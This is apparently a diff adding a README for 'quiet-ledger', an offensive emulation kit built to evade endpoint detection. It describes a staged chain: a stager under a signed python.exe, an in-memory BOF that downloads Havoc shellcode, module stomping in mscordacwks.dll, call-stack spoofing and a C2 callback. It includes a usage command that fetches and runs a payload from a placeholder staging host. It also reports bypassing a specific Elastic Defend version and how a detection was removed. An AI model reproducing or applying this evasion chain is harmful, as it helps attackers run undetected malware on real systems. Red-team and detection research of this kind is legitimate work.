@@ -1,0 +1,60 @@
+# quiet-ledger
+
+APT-style end-to-end emulation kit for authorized lab testing. It builds on the
+loader techniques from `edrEvasionLab` and adds a signed-runtime stager, a
+network payload fetch, and C2 transport blending.
+
+> **Disclaimer** — For authorized security testing and educational use only.
+> Run only in isolated lab VMs that you own or have explicit permission to test.
+
+## Architecture
+
+```
+stage1/      Signed-runtime stager (runs under signed python.exe)
+loader/      In-memory COFF/BOF loader + load_payload BOF (WinINet fetch -> module stomp -> CreateThread)
+c2/          HTTPS listener / redirector and SMB fallback notes
+validation/  Elastic alert checks and cleanup helpers
+```
+
+## Flow
+
+1. Victim runs the signed runtime host (e.g. `python.exe`) with `stage1/agent.py`.
+2. `agent.py` loads `loader/load_payload.x64.o` into memory using `loader/bof_loader.py`.
+3. The BOF downloads the configured payload URL over HTTP(S) into memory (no payload on disk).
+4. The BOF stomps the payload into `mscordacwks.dll!CLRDataCreateInstance`
+   (non-System32, `LoadLibraryEx DONT_RESOLVE_DLL_REFERENCES`) and starts a thread.
+5. The payload (customized + signature-patched Havoc shellcode) connects back to the C2 listener.
+
+## Usage (lab)
+
+```powershell
+# host payload over HTTP(S) (Kali or any staging host), then on target:
+python.exe stage1\agent.py http://<staging-host>:8080/havoc_patched.bin
+```
+
+The payload is fetched in memory only; `agent.py` keeps the signed host process
+alive after the BOF returns.
+
+## Validation
+
+Tested in an isolated lab against **Elastic Defend 9.6.2** (Detection mode,
+endpoint protections enabled) on Windows 11:
+
+- `stage1/agent.py` (running inside signed `python.exe`) loads `loader/load_payload.x64.o`
+  in memory, fetches the customized + signature-patched Havoc payload over HTTP,
+  stomps it into `mscordacwks.dll!CLRDataCreateInstance`, spoofs the
+  `NtProtectVirtualMemory` / `CreateThread` call stacks and starts the payload thread.
+- Havoc C2 session established (process `python.exe`) with **no Elastic runtime alerts**.
+- Note: an initial version triggered `Shellcode Execution via Python Script` because
+  `init_spoof()` allocated the Patch blob with an RWX `VirtualAlloc` (`unbacked_rwx`,
+  `allocate_shellcode`). Fixed by executing the embedded patch blob directly from
+  the BOF image (no RWX allocation).
+
+## Status
+
+- [x] `loader/load_payload.c` + `build_bof.bat` + `loader/bof_loader.py`
+- [x] `stage1/agent.py`
+- [x] Validated against Elastic Defend (Detection mode) with patched Havoc payload
+- [ ] C2 HTTPS redirector + SMB fallback config
+- [ ] Validation script (Elastic alerts before/after, cleanup)
+- [ ] Optional kernel BYOVD phase (separate repo/module; parked)
